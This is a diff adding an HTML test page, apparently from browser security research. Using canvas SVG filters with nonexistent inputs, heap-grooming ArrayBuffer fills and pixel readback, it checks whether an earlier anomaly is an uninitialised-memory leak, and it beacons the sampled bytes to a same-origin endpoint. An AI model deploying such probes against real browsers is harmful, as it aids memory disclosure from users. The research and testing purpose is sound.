@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V967A V956B anomaly groom+variance confirm (A)</title>
+</head><body>
+<pre id="out">V967A - Confirm V956B f1-f8 uniform c0c0c0 anomaly (324896/v597-style). Runs each case 3x with heap grooming between passes (ArrayBuffer fills 0x41/0xDE/0x7F patterns) and samples multiple offsets. If bytes remain constant c0c0c0 => deterministic fill/FP, not uninit heap residue. Step-beaconed. A-only; SB untouched.</pre>
+<svg width="0" height="0" style="position:absolute">
+  <filter id="f1" x="0" y="0" width="200" height="200" filterUnits="userSpaceOnUse"><feColorMatrix in="nonexistent" type="matrix" values="1 0 0 0 0  0 1 0 0 0  0 0 1 0 0  0 0 0 1 0"/></filter>
+  <filter id="f2" x="0" y="0" width="200" height="200" filterUnits="userSpaceOnUse"><feMerge><feMergeNode in="nonexistent"/></feMerge></filter>
+  <filter id="f3" x="0" y="0" width="200" height="200" filterUnits="userSpaceOnUse"><feComposite in="SourceGraphic" in2="nonexistent" operator="in"/></filter>
+  <filter id="f4" x="0" y="0" width="200" height="200" filterUnits="userSpaceOnUse"><feOffset in="nonexistent" dx="0" dy="0"/></filter>
+  <filter id="f5" x="-500" y="-500" width="100" height="100" filterUnits="userSpaceOnUse"><feOffset in="SourceGraphic" dx="0" dy="0"/></filter>
+  <filter id="f6" x="0" y="0" width="200" height="200" filterUnits="userSpaceOnUse"><feFlood flood-color="rgba(0,0,0,0)" x="500" y="500" width="10" height="10"/><feBlend in="SourceGraphic" in2="flood" mode="normal"/></filter>
+  <filter id="f7" x="0" y="0" width="200" height="200" filterUnits="userSpaceOnUse"><feGaussianBlur in="nonexistent" stdDeviation="2"/></filter>
+  <filter id="f8" x="0" y="0" width="200" height="200" filterUnits="userSpaceOnUse"><feDisplacementMap in="SourceGraphic" in2="nonexistent" scale="10"/></filter>
+</svg>
+<canvas id="c" width="200" height="200" style="position:absolute;left:-9999px"></canvas>
+<script>
+(function(){
+  'use strict';
+  var out=document.getElementById('out');
+  var ctx=document.getElementById('c').getContext('2d');
+  function say(s){ try{ out.textContent+='\n'+s; }catch(e){} }
+  var run="r"+Date.now().toString(36)+"-"+Math.random().toString(36).slice(2,8);
+  function bks(stage,body){ var msg=String(body==null?'':body).slice(0,900);
+    try{ var x=new XMLHttpRequest(); x.open('POST','/beacon/V967A-'+stage+'/'+run,false);
+      x.setRequestHeader('Content-Type','text/plain;charset=utf-8'); x.send(msg);}catch(e){}
+    say(stage+': '+msg);
+  }
+  function err(e){ return (e&&e.name)?(e.name+'|'+String(e.message||'').slice(0,160)):String(e); }
+  function groom(byteVal){
+    // allocate/fill/release varied buffers to perturb heap residue
+    try{
+      var arr=[];
+      for(var i=0;i<600;i++){ var b=new ArrayBuffer(4096); var u=new Uint8Array(b); for(var j=0;j<u.length;j+=97) u[j]=byteVal; arr.push(b); }
+      for(var i=0;i<300;i++) arr[i]=null;
+      arr=null;
+    }catch(e){}
+  }
+  function hx2(n){ var s=(n&255).toString(16); return s.length<2?'0'+s:s; }
+  function sampleMulti(u8){
+    var offs=[0, 400, 4000, 40000, 80000, 120000, 159976];
+    var parts=[];
+    for(var i=0;i<offs.length;i++){ var o=offs[i]; if(o+4>u8.length) continue; parts.push(o+':'+hx2(u8[o])+hx2(u8[o+1])+hx2(u8[o+2])+hx2(u8[o+3])); }
+    return parts.join(',');
+  }
+  function runCase(fid, pass, gval){
+    bks('T','fid='+fid+' pass='+pass+' groom=0x'+hx2(gval));
+    groom(gval);
+    ctx.clearRect(0,0,200,200);
+    ctx.fillStyle='rgba(128,128,128,0.5)';
+    ctx.fillRect(0,0,200,200);
+    ctx.save(); ctx.filter='url(#'+fid+')'; ctx.fillRect(0,0,200,200); ctx.restore();
+    var d=ctx.getImageData(0,0,200,200).data;
+    var nz=0, unexp=0, firstHex='', vary={};
+    for(var j=0;j<d.length;j++){
+      if(d[j]!==0) nz++;
+      if(d[j]!==0 && d[j]!==64 && d[j]!==63 && d[j]!==65 && d[j]!==128 && d[j]!==127 && d[j]!==129 && d[j]!==255 && d[j]!==254 && d[j]!==126){
+        unexp++; if(!firstHex && (j%4===0||firstHex.length<48)) firstHex+=hx2(d[j]);
+        vary[d[j]]=1;
+      }
+    }
+    var vk=Object.keys(vary).join('|');
+    bks('RES','fid='+fid+' p='+pass+' nz='+nz+' unexp='+unexp+' vkeys='+vk+' hex='+firstHex.slice(0,32)+' multi='+sampleMulti(d));
+  }
+
+  bks('L','loaded; confirm V956B c0c0c0 uniformity+groom variance');
+  var FILTERS=['f1','f2','f3','f4','f5','f6','f7','f8'];
+  var G=[0x41,0xDE,0x7F];
+  var fi=0, pi=0;
+  function step(){
+    try{
+      if(fi>=FILTERS.length){ bks('DONE','complete 8 filters x 3 passes w/ groom'); return; }
+      runCase(FILTERS[fi], pi+1, G[pi]);
+      pi++; if(pi>=3){ pi=0; fi++; }
+    }catch(e){ bks('ERR','fi='+fi+' pi='+pi+' '+err(e)); fi++; pi=0; }
+    setTimeout(step, 35);
+  }
+  step();
+})();
+</script></body></html>
